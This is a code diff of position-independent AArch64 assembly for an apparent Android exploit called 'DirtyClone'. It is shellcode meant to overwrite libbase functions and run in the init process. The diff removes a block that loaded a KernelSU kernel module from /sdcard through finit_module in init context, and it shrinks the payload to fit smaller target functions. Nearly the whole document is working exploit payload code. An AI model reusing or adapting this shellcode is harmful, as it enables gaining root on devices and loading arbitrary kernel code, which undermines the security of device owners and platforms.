@@ -1,6 +1,7 @@
 /*
- * DirtyClone init-side relay core (AArch64, position independent)
- * + Approach 4B: init-context KernelSU LKM preload from pre-staged path
+ * DirtyClone init-side relay core (AArch64, position independent).
+ * Compact version — Approach 4B preload removed so the payload fits
+ * smaller libbase functions (e.g. 768-byte ~LogMessage on 6.6.127).
  */
     .arch armv8-a
     .text
@@ -34,13 +35,6 @@ dc_path_env:
     .asciz  "PATH=/system/bin"
     .balign 4
 
-dc_ksu_ko_path:
-    .asciz  "/sdcard/Download/shark/kernelsu.ko"
-    .balign 4
-dc_ksu_params:
-    .asciz  ""
-    .balign 4
-
 dc_code:
     mov     x8, #174                /* __NR_getuid */
     svc     #0
@@ -50,25 +44,6 @@ dc_code:
     svc     #0
     cmp     w0, #1
     b.ne    dc_out
-
-    /* Approach 4B: attempt to load KernelSU LKM in init context */
-    mov     x0, #-100               /* AT_FDCWD */
-    adr     x1, dc_ksu_ko_path
-    mov     x2, #0                  /* O_RDONLY */
-    mov     x3, xzr
-    mov     x8, #56                 /* __NR_openat */
-    svc     #0
-    tbnz    x0, #63, dc_ksu_done
-    mov     x20, x0                 /* fd */
-    mov     x0, x20
-    adr     x1, dc_ksu_params
-    mov     x2, xzr
-    mov     x8, #273                /* __NR_finit_module */
-    svc     #0
-    mov     x0, x20
-    mov     x8, #57                 /* __NR_close */
-    svc     #0
-dc_ksu_done:
 
     /* Bind a one-shot mutex before forking. */
     mov     x0, #1                  /* AF_UNIX */
